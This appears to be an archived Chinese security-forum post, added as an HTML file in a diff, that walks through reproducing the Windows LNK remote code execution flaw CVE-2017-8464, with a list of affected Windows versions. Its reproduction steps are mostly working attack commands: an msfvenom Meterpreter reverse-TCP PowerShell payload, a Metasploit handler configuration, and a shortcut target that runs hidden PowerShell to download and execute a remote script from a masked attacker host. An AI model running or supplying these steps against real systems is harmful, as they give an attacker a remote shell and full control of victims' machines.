@@ -1,0 +1,200 @@
+<!DOCTYPE html>
+<html lang="zh-CN">
+
+<head>
+
+<meta charset="utf-8">
+
+<title>Microsoft Windows CVE-2017-8464 LNK 远程代码执行漏洞 完整复现</title>
+
+<style>
+
+body{
+
+    max-width:960px;
+
+    margin:40px auto;
+
+    font-family:Arial,sans-serif;
+
+    line-height:1.8;
+
+}
+
+img{
+
+    max-width:100%;
+
+}
+
+pre{
+
+    overflow:auto;
+
+}
+
+code{
+
+    background:#f5f5f5;
+
+    padding:2px 5px;
+
+}
+
+.meta{
+
+    color:#666;
+
+    margin-bottom:20px;
+
+}
+
+hr{
+
+    margin:20px 0;
+
+}
+
+</style>
+
+</head>
+
+<body>
+
+<p>
+
+<a href="../index.html">← 返回首页</a>
+
+</p>
+
+<h1>Microsoft Windows CVE-2017-8464 LNK 远程代码执行漏洞 完整复现</h1>
+
+<div class="meta">
+
+作者：Sonar
+
+<br>
+
+发布时间：2017-06-16 08:53:47
+
+<br>
+
+浏览：6663
+
+&nbsp;&nbsp;
+
+评论：19
+
+</div>
+
+<hr>
+
+
+                  <!-- Entry content -->
+                    <div class="entry_content">
+<h1 class="entry_title entry-title">Microsoft Windows CVE-2017-8464 LNK 远程代码执行漏洞 完整复现</h1>
+</div>
+ <!-- Full meta -->
+                    <div class="full_meta clearfix">
+                        <span class="meta_format"><i class="fa fa-file-text"></i></span>
+<span class="meta_date date updated">2017-06-16 08:53:47</span>
+<span class="meta_comments"><a href="articles-40472.html#comments">19</a></span>
+                        <span class="meta_author"><a href="members-profile-6921.html" title="Sonar" rel="author" class="article-meta-data"><i class="fa fa-user"></i>Sonar</a></span>
+                        <span class="meta_eyes">6663</span>
+                        <span class="meta_thumbs_up">1</span>                                            </div><!-- End Full meta -->
+<div class="entry_content">
+
+                    <div class="dropcap">很抱歉，这个CVE是我自己复现过把过程发到吐司里的，因为吐司并没有关于这个CVE的文章。<br>
+<br>
+该CVE复现并不是我原创的，下次在板块发帖会注意，以后这类的文章会发到技术讨论区。<br>
+<br>
+========================================<br>
+<br>
+2017年6月13日，微软官方发布编号为CVE-2017-8464的漏洞公告，官方介绍Windows系统在解析快捷方式时存在远程执行任意代码的高危漏洞，黑客可以通过U盘、网络共享等途径触发漏洞，完全控制用户系统，安全风险高危<br>
+具体详情如下:&nbsp; &nbsp;&nbsp; &nbsp;&nbsp; &nbsp;<br>
+<br>
+漏洞编号: CVE-2017-8464<br>
+漏洞名称: Microsoft Windows<br>
+官方评级:高危<br>
+漏洞利用条件和方式: 远程利用<br>
+漏洞影响范围: 桌面系统<br>
+<div class="quote"><blockquote>Microsoft Windows 10 Version 1607 for 32-bit Systems<br>
+Microsoft Windows 10 Version 1607 for x64-based Systems<br>
+Microsoft Windows 10 for 32-bit Systems<br>
+Microsoft Windows 10 for x64-based Systems<br>
+Microsoft Windows 10 version 1511 for 32-bit Systems<br>
+Microsoft Windows 10 version 1511 for x64-based Systems<br>
+Microsoft Windows 10 version 1703 for 32-bit Systems<br>
+Microsoft Windows 10 version 1703 for x64-based Systems<br>
+Microsoft Windows 7 for 32-bit Systems SP1<br>
+Microsoft Windows 7 for x64-based Systems SP1<br>
+Microsoft Windows 8.1 for 32-bit Systems<br>
+Microsoft Windows 8.1 for x64-based Systems<br>
+Microsoft Windows RT 8.1</blockquote></div><br>
+服务器系统<br>
+<div class="quote"><blockquote>Microsoft Windows Server 2008 R2 for Itanium-based Systems SP1<br>
+Microsoft Windows Server 2008 R2 for x64-based Systems SP1<br>
+Microsoft Windows Server 2008 for 32-bit Systems SP2<br>
+Microsoft Windows Server 2008 for Itanium-based Systems SP2<br>
+Microsoft Windows Server 2008 for x64-based Systems SP2<br>
+Microsoft Windows Server 2012<br>
+Microsoft Windows Server 2012 R2<br>
+Microsoft Windows Server 2016</blockquote></div><br>
+
+<br>
+<strong>漏洞简介</strong><br>
+<br>
+RCE漏洞存在于Windows处理LNK文件的环节。攻击者利用漏洞可以获得与本地用户相同的用户权限。被使用此漏洞攻击时，用户权限较少的账户相较管理员权限的用户受到的影响更小。<br>
+攻击者可以给受害者一个恶意的LNK 文件和关联的恶意二进制，文件可以存放在可移动磁盘或远程共享中。当用户用 Windows 资源管理器或任何其他能够解析LNK文件的软件，打开此驱动器 （或远程共享） 时，恶意文件就会在目标系统上执行攻击者的代码。<br>
+<br>
+<strong>漏洞复现</strong><br>
+<br>
+#1<br>
+<br>
+使用msfvenom生成ps1文件<br>
+<br>
+命令如下：<div id="code0"><pre><code>msfvenom -p windows/x64/meterpreter/reverse_tcp LHOST=*.*.*.* LPORT=**** -f psh-reflection &gt;***.ps1</code></pre></div>#2<br>
+<br>
+将生成的ps1文件放到web目录下，使该文件可以被HTTP访问。<br>
+<br>
+#3<br>
+<br>
+metasploit做以下相关配置:<div id="code1"><pre><code>msf &gt; use exploit/multi/handler<br>
+msf exploit(handler) &gt; set payload windows/x64/meterpreter/reverse_tcp<br>
+msf exploit(handler) &gt; set LHOST *.*.*.*<br>
+msf exploit(handler) &gt; set LPORT ****<br>
+msf exploit(handler) &gt; run</code></pre></div>#4<br>
+创建快捷方式<div id="code2"><pre><code>powershell -windowstyle hidden -exec bypass -c "IEX (New-Object Net.WebClient).DownloadString('http://*.*.*.*/sonar.ps1');xx.ps1"</code></pre></div>#5<br>
+<br>
+执行这个快捷方式<br>
+<br>
+<div class="wp-caption aligncenter"><a href="https://www.t00ls.com/attachments/month_1706/1706160853e4ebbea7ba117edd.png" class="hover-img popup_link" title=""><img src="https://www.t00ls.com/attachments/month_1706/1706160853e4ebbea7ba117edd.png" class="size-full visible animated" width="480px"></a></div><br>
+<br>
+TCV=0</div>
+</div>
+<!-- End Entry content -->
+<div class="bottom_wrapper">
+                    <!-- Entry categories -->
+            	<div class="entry_tags categories">
+                	<span><i class="fa fa-folder-open"></i> 类别</span>
+<a href="Penetration-articles.html">渗透测试</a></div>
+<!-- End Entry categories -->
+                </div>
+    <div>
+<!-- Panel title -->
+<div class="panel_title">
+        <h4>关于作者</h4>
+    </div>
+</div>
+<!-- Author box -->
+<div class="author_box"><img src="https://www.t00ls.com/uc_server/data/avatar/000/00/69/21_avatar_middle.jpg" class="dzavatar"><div class="description"><a class="bio" href="members-profile-6921.html"><span>Sonar</span></a><span class="posts">25篇文章</span><span class="posts">343篇回复</span><span class="verify"></span>
+        <p><span class="vcard author"><span class="fn">喷子</span></span></p>
+        <ul class="social_icons">
+                                </ul>
+    </div>
+</div>
+
+
+</body>
+
+</html>
